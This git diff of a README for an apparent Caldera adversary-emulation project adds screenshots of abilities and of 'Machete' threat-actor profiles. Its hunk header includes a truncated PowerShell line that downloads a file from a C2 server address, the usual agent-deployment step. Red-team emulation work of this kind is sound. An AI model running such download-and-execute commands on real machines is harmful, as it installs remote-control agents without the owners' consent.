@@ -37,9 +37,11 @@ $server="http://172.16.150.10:8888";$url="$server/file/download";$wc=New-Object 
 
 ## Abilities
 Abilities are the CMD/PowerShell/bash commands that will be run on the agents. Calerda comes with many, many pre-configured abilities. You can add your own custom abilities, or you can edit the pre-existing ones. In this case, we have edited some pre-configured abilities, as well as created our own. Our own abilities are denoted with the (Project) name.
+<br>![image](https://user-images.githubusercontent.com/71150744/235331596-732237e5-9928-4f8e-b817-c56c0486dbc0.png)
 
 ## Adversaries
 Once you have created your abilities, it is time to create an adversary profile. Abilities can be added to the adversary profile. The order of abilities can be changed here. Additionally, abilities can be edited here. We have created some "Machete TTP-X" adversaries to display certain TTPS from this threat actor.
+<br>![image](https://user-images.githubusercontent.com/71150744/235331618-fbc11fce-2f16-4c92-b257-b255f227b815.png)
 
 
 ## Operations
